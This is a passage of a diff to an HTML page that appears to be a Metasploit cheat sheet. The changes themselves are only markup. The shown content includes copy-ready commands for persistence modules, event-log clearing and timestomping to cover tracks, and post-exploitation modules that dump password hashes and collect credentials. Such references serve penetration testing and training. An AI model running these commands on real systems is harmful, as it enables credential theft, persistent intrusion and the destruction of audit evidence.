+<pre class="src src-shell"><code>run post/windows/manage/persistence_exe <span style="color: var(--clr-variable); background-color: var(--bg-variable);">STARTUP</span>=SCHEDULER
 run post/linux/manage/cron_persistence
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgd222b1c" class="outline-3">
-<h3 id="orgd222b1c">Covering Tracks</h3>
-<div class="outline-text-3" id="text-orgd222b1c">
+<div id="outline-container-org06166e7" class="outline-3">
+<h3 id="org06166e7">Covering Tracks</h3>
+<div class="outline-text-3" id="text-org06166e7">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a75c74c1b2af4a87bee18ee5c9f776c6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_999d09db44684e1cbc39f248ccfc065a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a75c74c1b2af4a87bee18ee5c9f776c6=document.querySelector('button[name=btn_a75c74c1b2af4a87bee18ee5c9f776c6]');
-copyBtnbtn_a75c74c1b2af4a87bee18ee5c9f776c6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`clearev         # clear Windows event logs (Security, System, Application)\ntimestomp C:\\evil.exe -m \"01/01/2020 12:00:00\"   # modify file timestamps\n`);copyBtnbtn_a75c74c1b2af4a87bee18ee5c9f776c6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a75c74c1b2af4a87bee18ee5c9f776c6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_999d09db44684e1cbc39f248ccfc065a=document.querySelector('button[name=btn_999d09db44684e1cbc39f248ccfc065a]');
+copyBtnbtn_999d09db44684e1cbc39f248ccfc065a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`clearev         # clear Windows event logs (Security, System, Application)\ntimestomp C:\\evil.exe -m \"01/01/2020 12:00:00\"   # modify file timestamps\n`);copyBtnbtn_999d09db44684e1cbc39f248ccfc065a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_999d09db44684e1cbc39f248ccfc065a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">clearev         <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">clear Windows event logs (Security, System, Application)
+<pre class="src src-shell"><code>clearev         <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">clear Windows event logs (Security, System, Application)
 </span>timestomp C:\evil.exe -m <span style="color: var(--clr-string); background-color: var(--bg-string);">"01/01/2020 12:00:00"</span>   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">modify file timestamps</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org4575175" class="outline-2">
-<h2 id="org4575175">Post-Exploitation Modules</h2>
-<div class="outline-text-2" id="text-org4575175">
+<div id="outline-container-org30245b2" class="outline-2">
+<h2 id="org30245b2">Post-Exploitation Modules</h2>
+<div class="outline-text-2" id="text-org30245b2">
 <p>
 Once in a Meterpreter session, run post modules directly:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_812b3fd9a0be428abbf5978f157903a1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_71a91f7a3ce442ac80665dc8bfd4bbd6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_812b3fd9a0be428abbf5978f157903a1=document.querySelector('button[name=btn_812b3fd9a0be428abbf5978f157903a1]');
-copyBtnbtn_812b3fd9a0be428abbf5978f157903a1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`run post/windows/gather/hashdump\nrun post/multi/gather/env\nrun post/windows/gather/enum_shares\nrun post/windows/gather/credentials/credential_collector\nrun post/multi/recon/local_exploit_suggester\n\n# Or background the session and use modules from msfconsole\nbackground\nuse post/windows/gather/hashdump\nset SESSION 1\nrun\n`);copyBtnbtn_812b3fd9a0be428abbf5978f157903a1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_812b3fd9a0be428abbf5978f157903a1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_71a91f7a3ce442ac80665dc8bfd4bbd6=document.querySelector('button[name=btn_71a91f7a3ce442ac80665dc8bfd4bbd6]');
+copyBtnbtn_71a91f7a3ce442ac80665dc8bfd4bbd6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`run post/windows/gather/hashdump\nrun post/multi/gather/env\nrun post/windows/gather/enum_shares\nrun post/windows/gather/credentials/credential_collector\nrun post/multi/recon/local_exploit_suggester\n\n# Or background the session and use modules from msfconsole\nbackground\nuse post/windows/gather/hashdump\nset SESSION 1\nrun\n`);copyBtnbtn_71a91f7a3ce442ac80665dc8bfd4bbd6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_71a91f7a3ce442ac80665dc8bfd4bbd6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">run post/windows/gather/hashdump
+<pre class="src src-shell"><code>run post/windows/gather/hashdump
 run post/multi/gather/env
 run post/windows/gather/enum_shares
 run post/windows/gather/credentials/credential_collector
@@ -1155,13 +1155,13 @@ run post/multi/recon/local_exploit_suggester
 use post/windows/gather/hashdump
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">set</span> SESSION 1
 run
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgc443a02" class="outline-2">
-<h2 id="orgc443a02">Tips</h2>
-<div class="outline-text-2" id="text-orgc443a02">
+<div id="outline-container-orgc5c5e5d" class="outline-2">
+<h2 id="orgc5c5e5d">Tips</h2>
+<div class="outline-text-2" id="text-orgc5c5e5d">
 <ul class="org-ul">
 <li>Migrate immediately after getting a session — the initial
 exploited process is often unstable; <code>explorer.exe</code> or
